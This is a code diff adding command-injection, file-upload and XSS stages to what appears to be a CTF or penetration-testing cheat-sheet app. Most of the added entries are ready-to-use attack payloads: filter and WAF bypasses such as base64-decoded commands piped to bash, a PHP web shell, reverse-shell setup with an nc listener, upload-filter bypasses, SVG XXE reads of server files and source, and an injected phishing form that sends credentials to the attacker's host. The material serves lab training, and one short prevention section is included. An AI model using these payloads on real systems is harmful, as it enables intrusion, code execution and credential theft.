@@ -54,6 +54,30 @@ const resources = {
   "dirtyPipe": {
     "name": "CVE-2022-0847 — Dirty Pipe",
     "url": "https://dirtypipe.cm4all.com/"
+  },
+  "payloadsCmdi": {
+    "name": "PayloadsAllTheThings — Command Injection",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection"
+  },
+  "owaspCmdi": {
+    "name": "OWASP — OS Command Injection Defense Cheat Sheet",
+    "url": "https://cheatsheetseries.owasp.org/cheatsheets/OS_Command_Injection_Defense_Cheat_Sheet.html"
+  },
+  "payloadsUpload": {
+    "name": "PayloadsAllTheThings — Upload Insecure Files",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files"
+  },
+  "owaspUpload": {
+    "name": "OWASP — File Upload Cheat Sheet",
+    "url": "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html"
+  },
+  "portswiggerXss": {
+    "name": "PortSwigger — Cross-site scripting",
+    "url": "https://portswigger.net/web-security/cross-site-scripting"
+  },
+  "payloadsXss": {
+    "name": "PayloadsAllTheThings — XSS Injection",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XSS%20Injection"
   }
 };
 
@@ -338,8 +362,303 @@ const stages = [
     ]
   },
   {
+    "id": "web-command-injection",
+    "title": "04 — Web Exploitation (Command Injection)",
+    "purpose": "Execute OS commands through an unsanitized input, then peel back blacklist and WAF filters one layer at a time.",
+    "when": "When a web input feeds a system command (ping, DNS lookup, file creation, conversion). Confirm execution with an operator, then bypass each filter in turn: operator, space, slash, blacklisted command.",
+    "references": [
+      "payloadsCmdi",
+      "owaspCmdi"
+    ],
+    "commands": [],
+    "sections": [
+      {
+        "id": "cmdi-inject",
+        "title": "Operators & injection",
+        "purpose": "Append your own command to the one the server intended to run.",
+        "commands": [
+          {
+            "id": "cmdi-operators",
+            "title": "Injection operators",
+            "code": "127.0.0.1; whoami      # ;  \\n  &  &&  |  ||",
+            "when": "Confirm the injection first; the new-line is the operator most often left out of a blacklist.",
+            "description": "A semicolon and a new-line (\\n) always run both commands. & runs the first in the background then the second; && runs the second only if the first succeeds. | pipes the first command's output into the second (handy to hide the original ping output); || runs the second only if the first fails. Windows cmd.exe accepts & && | || but not the semicolon; PowerShell also accepts it."
+          },
+          {
+            "id": "cmdi-url-encode",
+            "title": "URL-encode the operators (Burp Ctrl+U)",
+            "code": "%0a=\\n   %09=tab   %20=space   %26=&   %3b=;   %7c=|",
+            "when": "Sending the payload inside an HTTP parameter.",
+            "description": "Special characters must be URL-encoded or the web server reads them at the HTTP layer before the shell does (a raw & splits parameters, not commands). In Burp, select ONLY the value after the = and press Ctrl+U; never encode the = of the parameter itself or the parameter loses its value."
+          },
+          {
+            "id": "cmdi-functions",
+            "title": "Vulnerable sink functions",
+            "code": "PHP: system exec shell_exec passthru popen\nNodeJS: child_process.exec",
+            "description": "Spot these in a code review: user input reaching them unsanitized is command injection. NodeJS child_process.spawn does not use a shell by default, so the semicolon usually does nothing there. Command injection runs OS commands; code injection (e.g. PHP eval) runs language code."
+          }
+        ]
+      },
+      {
+        "id": "cmdi-space",
+        "title": "Bypass blacklisted spaces",
+        "purpose": "Separate arguments when the space character itself is filtered.",
+        "commands": [
+          {
+            "id": "cmdi-tab",
+            "title": "Tab instead of space",
+            "code": "ip=127.0.0.1%0als%09-la",
+            "description": "%09 (tab) separates arguments exactly like a space on both Linux and Windows. Here %0a is the separator (new-line) and %09 replaces the space between ls and -la."
+          },
+          {
+            "id": "cmdi-ifs",
+            "title": "${IFS} instead of space",
+            "code": "ip=127.0.0.1%0als${IFS}-la",
+            "description": "The IFS environment variable defaults to space and tab, so ${IFS} expands to a separator wherever a space is needed."
+          },
+          {
+            "id": "cmdi-brace",
+            "title": "Brace expansion",
+            "code": "ip=127.0.0.1%0a{ls,-la}",
+            "description": "Bash brace expansion inserts spaces between comma-separated items, so {ls,-la} runs ls -la. Bash only: /bin/sh (dash) does not expand braces, so this fails when the sink shell is not bash."
+          }
+        ]
+      },
+      {
+        "id": "cmdi-chars",
+        "title": "Bypass blacklisted characters",
+        "purpose": "Rebuild filtered characters such as / and ; from shell variables.",
+        "commands": [
+          {
+            "id": "cmdi-varsub",
+            "title": "Slash and semicolon from env vars",
+            "code": "${PATH:0:1}         # /\n${LS_COLORS:10:1}   # ;",
+            "description": "Substring expansion ${VAR:offset:length} pulls one character out of a variable. ${PATH:0:1} is / (PATH starts with /usr...), and ${LS_COLORS:10:1} is a semicolon. Lets you write paths and operators without typing the blacklisted character."
+          },
+          {
+            "id": "cmdi-shift",
+            "title": "Character shifting (tr)",
+            "code": "$(tr '!-}' '\"-~'<<<'[')",
+            "description": "When even the backslash is filtered, produce it at runtime by shifting a neighbouring ASCII character with tr (here [ becomes a backslash). From PayloadsAllTheThings."
+          }
+        ]
+      },
+      {
+        "id": "cmdi-commands",
+        "title": "Bypass blacklisted commands",
+        "purpose": "Break up a blacklisted command name so the filter misses it but the shell still runs it.",
+        "commands": [
+          {
+            "id": "cmdi-quotes",
+            "title": "Insert quotes",
+            "code": "w'h'o'am'i\nw\"h\"o\"am\"i",
+            "description": "Empty quotes between letters are stripped by the shell before execution, so the process runs whoami while the literal string never appears in the request. Do not mix the two quote types in one word."
+          },
+          {
+            "id": "cmdi-backslash",
+            "title": "Backslash and $@",
+            "code": "w\\hoami\nwho$@ami",
+            "description": "A backslash before a normal character is ignored by the shell, and $@ expands to nothing. Both split the word for the filter while the shell still runs whoami."
+          },
+          {
+            "id": "cmdi-caret",
+            "title": "Caret (Windows)",
+            "code": "who^ami",
+            "description": "On Windows cmd.exe the caret is the escape character and is removed at runtime, the equivalent of the Linux quote and backslash tricks."
+          }
+        ]
+      },
+      {
+        "id": "cmdi-obfuscation",
+        "title": "Advanced obfuscation",
+        "purpose": "Transform the whole command to slip past stronger filters and WAFs.",
+        "commands": [
+          {
+            "id": "cmdi-case",
+            "title": "Case manipulation",
+            "code": "$(tr \"[A-Z]\" \"[a-z]\"<<<\"WhOaMi\")",
+            "description": "Send the command in mixed case and lower-case it at runtime with tr. Windows commands are already case-insensitive, so WhoAmI works as-is there."
+          },
+          {
+            "id": "cmdi-reverse",
+            "title": "Reversed command",
+            "code": "$(rev<<<'imaohw')",
+            "description": "Store the command reversed and flip it back with rev at runtime, so the real word never appears in the request."
+          },
+          {
+            "id": "cmdi-base64",
+            "title": "Base64-encoded command",
+            "code": "bash<<<$(base64 -d<<<d2hvYW1p)",
+            "description": "Encode the command (echo -n whoami | base64 gives d2hvYW1p), then decode and pipe it into bash at runtime. Defeats filters that match the command text directly."
+          },
+          {
+            "id": "cmdi-tools",
+            "title": "Obfuscation tools & WAF detection",
+            "code": "wafw00f <url>        # fingerprint the WAF\nBashfuscator / Invoke-DOSfuscation",
+            "description": "wafw00f identifies the WAF so you know what to evade. Bashfuscator (Linux) and DOSfuscation (Windows) generate obfuscated one-liners automatically when the manual tricks are not enough."
+          }
+        ]
+      },
+      {
+        "id": "cmdi-prevention",
+        "title": "Prevention",
+        "purpose": "How to close the bug for the report and the fix.",
+        "commands": [
+          {
+            "id": "cmdi-prevent",
+            "title": "Validate input, avoid the shell",
+            "code": "filter_var($ip, FILTER_VALIDATE_IP)\npreg_replace('/[^A-Za-z0-9.]/', '', $in)   # whitelist",
+            "description": "Validate against a strict type (an IP with FILTER_VALIDATE_IP) or a whitelist of allowed characters, never a blacklist. Prefer language APIs over shell calls (escapeshellarg/escapeshellcmd, or drop system() entirely). Add a WAF such as ModSecurity or Cloudflare as defence in depth."
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "web-file-upload",
+    "title": "05 — Web Exploitation (File Upload)",
+    "purpose": "Upload executable code for RCE, or abuse a limited uploader (SVG/XML) to read server files.",
+    "when": "When the app accepts a file. RCE needs three things at once: the file is accepted, you can reach its URL, and the server executes it instead of serving it.",
+    "references": [
+      "payloadsUpload",
+      "owaspUpload"
+    ],
+    "commands": [],
+    "sections": [
+      {
+        "id": "upload-shells",
+        "title": "Web shell & reverse shell",
+        "purpose": "The payloads you upload once an executable file gets through.",
+        "commands": [
+          {
+            "id": "upload-webshell",
+            "title": "PHP web shell",
+            "code": "<?php system($_REQUEST['cmd']); ?>",
+            "when": "Once an executable file lands somewhere you can browse to.",
+            "description": "Upload it, then call it with ?cmd=id (e.g. /uploads/shell.php?cmd=cat%20/flag.txt). $_REQUEST catches both GET and POST. Always confirm execution with curl: the browser caches images and may hide the <?php ?> tags."
+          },
+          {
+            "id": "upload-revshell",
+            "title": "PHP reverse shell",
+            "code": "cp /usr/share/webshells/php/php-reverse-shell.php shell.phar\n# set $ip (tun0) and $port inside, catch with: nc -nvlp <port>",
+            "description": "pentestmonkey's shell is more reliable than msfvenom's php/reverse_php, which executes but often does not call back. Edit the IP/port inside the file (lines 49-50) before uploading, start the listener, then browse to the file to fire it."
+          }
+        ]
+      },
+      {
+        "id": "upload-bypass",
+        "title": "Bypass upload filters",
+        "purpose": "Get a forbidden extension or content past the validation.",
+        "commands": [
+          {
+            "id": "upload-client",
+            "title": "Client-side bypass",
+            "code": "# Burp: change filename=\"shell.php\" in POST /upload.php\n# or DevTools: delete onchange=\"checkFile(this)\"",
+            "description": "If the error appears instantly with no network request, the validation is front-end only. Intercept the upload in Burp and rename the file, or remove the JS validation handler in the inspector."
+          },
+          {
+            "id": "upload-blacklist",
+            "title": "Blacklisted extensions",
+            "code": "shell.phar     shell.phtml",
+            "description": "On default Apache/PHP only .php, .phar and .phtml execute (FilesMatch .+\\.ph(ar|p|tml)$). If .php is blocked, .phar is the usual key. Passing the filter (file uploaded) is not the same as executing: test with curl. When fuzzing in Burp Intruder, group results by the response MESSAGE, not the exact length."
+          },
+          {
+            "id": "upload-whitelist",
+            "title": "Whitelist / double extension",
+            "code": "shell.jpg.php        # double extension\nshell.php.jpg        # reverse double extension\nshell.jpg.phar       # strict Apache: must END in an exec ext",
+            "description": "A whitelist regex without an end anchor ($) only checks that the name contains an allowed extension. Double extension works when the server executes on the LAST extension; reverse double extension abuses a misconfigured Apache that executes on an earlier one. If Apache is strict, the file must end in an executable extension."
+          },
+          {
+            "id": "upload-type",
+            "title": "Content-Type & magic bytes",
+            "code": "Content-Type: image/jpeg     # change the file's MIME\nGIF8;                        # magic bytes, before <?php",
+            "description": "Two separate checks. Change the uploaded file's Content-Type header to an allowed MIME, and/or prepend image magic bytes (GIF8 for GIF) so a content-sniff passes while the PHP below still runs."
+          }
+        ]
+      },
+      {
+        "id": "upload-limited",
+        "title": "Limited uploads — SVG XXE",
+        "purpose": "When only images or XML are allowed, pivot to XXE file read.",
+        "commands": [
+          {
+            "id": "upload-svg-flag",
+            "title": "SVG XXE — read a file",
+            "code": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE svg [ <!ENTITY xxe SYSTEM \"file:///flag.txt\"> ]>\n<svg>&xxe;</svg>",
+            "description": "An SVG is XML, so a vulnerable parser resolves external entities. Upload this to read any file the web user can; the content appears where the SVG is rendered."
+          },
+          {
+            "id": "upload-svg-source",
+            "title": "SVG XXE — read PHP source",
+            "code": "<!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=upload.php\">",
+            "description": "Reading a .php file directly would execute it. The php://filter base64 wrapper returns the source encoded instead; decode it locally with base64 -d."
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "web-xss",
+    "title": "06 — Web Exploitation (XSS)",
+    "purpose": "Inject JavaScript that runs in a victim's browser to steal cookies, deface, or phish.",
+    "when": "When your input is reflected into the page. Find where it lands (View Source / Ctrl+U), then adapt the payload to that exact context.",
+    "references": [
+      "portswiggerXss",
+      "payloadsXss"
+    ],
+    "commands": [],
+    "sections": [
+      {
+        "id": "xss-discovery",
+        "title": "Types & discovery",
+        "purpose": "Classify the XSS and find a working reflection.",
+        "commands": [
+          {
+            "id": "xss-types",
+            "title": "The three types",
+            "code": "stored  |  reflected  |  DOM-based",
+            "description": "Stored: payload saved server-side (DB) and served to every visitor, the most dangerous. Reflected: payload echoed straight back in the HTTP response, needs the victim to open a crafted link. DOM-based: never reaches the server; JS reads a source (location.hash, document.URL) and writes it to a sink (innerHTML, eval) in the browser."
+          },
+          {
+            "id": "xss-discover",
+            "title": "Discovery with XSStrike",
+            "code": "python xsstrike.py -u \"http://target/?p=val&q=val\"",
+            "when": "Quote the whole URL or the shell splits & into background jobs.",
+            "description": "Tests each parameter and reports reflections and working payloads. Passive scanning reads the front-end JS for dangerous sinks; always confirm a hit by hand in the browser since false positives are common. XSS is not only in form fields: headers like User-Agent or Cookie can be reflected too."
+          },
+          {
+            "id": "xss-probe",
+            "title": "Proof-of-concept payloads",
+            "code": "<script>alert(document.cookie)</script>\n\"><img src=x onerror=alert(document.cookie)>",
+            "description": "Start with a context-appropriate probe. The <img onerror> form fires when the broken image fails to load and works in many contexts where <script> is stripped. Swap window.origin for document.cookie to show the session cookie."
+          }
+        ]
+      },
+      {
+        "id": "xss-exploit",
+        "title": "Exploitation",
+        "purpose": "Turn a confirmed XSS into defacing or credential theft.",
+        "commands": [
+          {
+            "id": "xss-deface",
+            "title": "Defacing (stored)",
+            "code": "<script>document.title='Hacked'</script>\n<script>document.body.style.background='#000'</script>\n<script>document.body.innerHTML='<h1>Owned</h1>'</script>",
+            "description": "Stored XSS changes the page for every visitor. innerHTML on the whole body replaces the visible content; inject it last if you combine several payloads, since it can wipe the earlier ones."
+          },
+          {
+            "id": "xss-phish",
+            "title": "Phishing form injection",
+            "code": "document.write('<form action=http://TUN0:PORT><input name=username><input type=password name=password><input type=submit value=Login></form>');document.getElementById('urlform').remove();",
+            "when": "Reflected XSS on a page that renders your input as HTML.",
+            "description": "Write a fake login form pointing at your host and remove the original input (comment out the rest with an HTML comment) so the page looks legit. Catch the creds with nc -lvnp PORT, or a small PHP script that logs them and redirects to the real login so the victim notices nothing."
+          }
+        ]
+      }
+    ]
+  },
+  {
     "id": "login-authentication",
-    "title": "04 — Authentication Testing",
+    "title": "07 — Authentication Testing",
     "purpose": "Recognize authentication mechanisms, audit signals and limitations of password testing tools.",
     "when": "Use only in isolated training labs or an explicitly approved authentication audit. Use synthetic accounts and respect lockout and request limits.",
     "references": [
@@ -418,7 +737,7 @@ const stages = [
   },
   {
     "id": "foothold-access",
-    "title": "05 — Access & Foothold",
+    "title": "08 — Access & Foothold",
     "purpose": "Move files to and from the target and catch a shell once you have code execution.",
     "when": "After you have a way to run commands on the target (web shell, deployed app, service). Serve a file from your machine, pull it onto the target, and catch any reverse shell.",
     "references": [
@@ -478,7 +797,7 @@ const stages = [
   },
   {
     "id": "privilege-escalation-linux",
-    "title": "06 — Privilege Escalation (Linux)",
+    "title": "09 — Privilege Escalation (Linux)",
     "purpose": "Enumerate the host, find a misconfiguration or vulnerable component, and escalate to root.",
     "when": "After getting a foothold as an unprivileged user. Enumerate first (automated + quick wins), then follow the lead you found: sudo rights, SUID, writable libraries, or a vulnerable sudo/kernel/polkit version.",
     "references": [
@@ -616,7 +935,7 @@ const stages = [
   },
   {
     "id": "local-listening-services",
-    "title": "07 — Pivoting & Local Enumeration",
+    "title": "10 — Pivoting & Local Enumeration",
     "purpose": "Inspect listening sockets and service exposure on your own Linux host.",
     "when": "Use during local administration, hardening and authorized lab troubleshooting.",
     "references": [
@@ -698,7 +1017,7 @@ const stages = [
   },
   {
     "id": "shell-diagnostics",
-    "title": "08 — Toolbox",
+    "title": "11 — Toolbox",
     "purpose": "Recognize common command-line mistakes and distinguish shell commands from protocol clients.",
     "commands": [],
     "sections": [
